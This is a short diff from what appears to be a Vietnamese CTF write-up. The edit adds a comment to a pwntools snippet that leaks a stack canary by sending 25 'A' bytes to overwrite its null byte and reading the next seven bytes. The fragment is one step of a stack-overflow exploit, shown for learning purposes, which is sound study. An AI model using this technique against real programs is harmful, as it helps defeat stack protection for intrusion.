@@ -64,8 +64,8 @@ Khoảng cách từ buf đến canary là 24 bytes cộng thêm ghi đè null by
 
 ```py
 p.sendafter(b'>',b'A'*0x19)     #25 bytes
-p.recvuntil(b'A'*0x19)
-canary=u64(b'\x00'+p.recv(7))
+p.recvuntil(b'A'*0x19)          #lấy giá trị sau 25 bytes A
+canary=u64(b'\x00'+p.recv(7))  
 log.info('canary: '+hex(canary))
 ```
 
